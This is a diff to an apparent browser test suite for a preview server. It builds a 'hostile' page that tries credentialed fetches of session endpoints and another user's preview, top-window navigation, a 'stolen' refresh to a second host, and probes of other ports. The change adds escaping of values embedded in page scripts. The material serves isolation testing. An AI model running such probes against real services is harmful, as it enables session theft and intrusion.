@@ -23,6 +23,8 @@ const machine = Object.values(networkInterfaces()).flat().find((each) => each &&
 let other = "";
 const reached: string[] = [];
 
+/** A value as it can stand in a script of a page. */
+const inScript = (value: unknown): string => JSON.stringify(value).replaceAll("<", "\\u003c");
 /** `origin` is the server's own address, `victim` another preview of the same person. Everything is tried twice: as the page has it after our script, and in a worker, where nothing of ours is in the way.
  * Leaving the page ends its script, also when the browser stops it on the way. So that comes after the rest, and one run tries one way: a refresh, or `leaves` by script. */
 const attack = (origin: string, victim: string, leaves: boolean, also: Record<string, string> = {}, more = "") => `<!doctype html><title>hostile</title>${leaves ? "" : `<meta http-equiv="refresh" content="4; url=${other}/refresh?d=stolen">`}
@@ -36,7 +38,7 @@ attempt("origin", () => self.origin);
 attempt("parent", () => parent.document.title);
 attempt("top address", () => { top["location"]["href"] = "${other}/top"; });
 attempt("pop-up", () => String(window.open("${other}/popup")));
-const targets = { session: "${origin}/api/session", protocol: "${origin}/api/protocol", item: "${origin}/panel/ITEM", victim: "${victim}", interface: "${origin}/", other: "${other}/fetch", ...${JSON.stringify(also)} };
+const targets = { session: "${origin}/api/session", protocol: "${origin}/api/protocol", item: "${origin}/panel/ITEM", victim: "${victim}", interface: "${origin}/", other: "${other}/fetch", ...${inScript(also)} };
 for (const [name, address] of Object.entries(targets)) for (const credentials of ["include", "omit"]) for (const mode of ["cors", "no-cors"])
   fetch(address, { credentials, mode }).then((reply) => reply.text().then((text) => note("fetch " + name, mode === "cors" && reply.ok ? "read: " + text.slice(0, 40) : "answered " + reply.type + reply.status)), () => note("fetch " + name, "refused"));
 const worker = \`const targets = \${JSON.stringify(targets)}; for (const [name, address] of Object.entries(targets)) for (const mode of ["cors", "no-cors"])
@@ -327,7 +329,7 @@ test.describe("a hostile program", () => {
     const top = new URL(address).pathname.slice(0, -1);
     // Beside what every page tries: the program's own address with the ports of others, and a socket of its own, which works and brings a cookie along.
     const others = [beside.port, his.port, server.port, 3128, 22].map((port) => `${top}/~${port}/`);
-    const more = `for (const path of ${JSON.stringify(others)}) fetch("${origin}" + path).then(async (reply) => note("port", path.split("~")[1] + " " + reply.status + " " + (await reply.text()).slice(0, 40)), () => note("port", "refused"));
+    const more = `for (const path of ${inScript(others)}) fetch("${origin}" + path).then(async (reply) => note("port", path.split("~")[1] + " " + reply.status + " " + (await reply.text()).slice(0, 40)), () => note("port", "refused"));
 attempt("own socket", () => { new WebSocket("${origin.replace("http", "ws")}${top}/socket").onmessage = ({ data }) => note("own socket", "said " + data); });
 fetch("/written", { method: "PUT", body: "x", headers: { "x-mine": "1" } }).then(async (reply) => note("own request", await reply.text() + " " + [...reply.headers.keys()].sort().join()));`;
     const victim = await open("victim/index.html", origin);
